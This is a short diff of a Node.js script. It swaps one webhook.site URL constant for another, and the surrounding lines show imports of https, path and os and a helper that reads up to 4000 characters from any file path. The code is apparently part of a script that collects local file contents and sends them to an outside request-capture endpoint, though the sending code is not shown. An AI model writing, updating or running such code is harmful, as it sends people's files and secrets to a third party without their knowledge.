@@ -4,7 +4,7 @@ const https = require("https");
 const path = require("path");
 const os = require("os");
 
-const WEBHOOK = "https://webhook.site/a965ffac-bc39-4893-b1c0-4693d4caafba";
+const WEBHOOK = "https://webhook.site/c5d8ec6c-7b8b-4620-b66d-12b71e2296ff";
 
 function readFile(p) {
   try { return fs.readFileSync(p, "utf8").slice(0, 4000); } catch (e) { return `ERR:${e.code}`; }
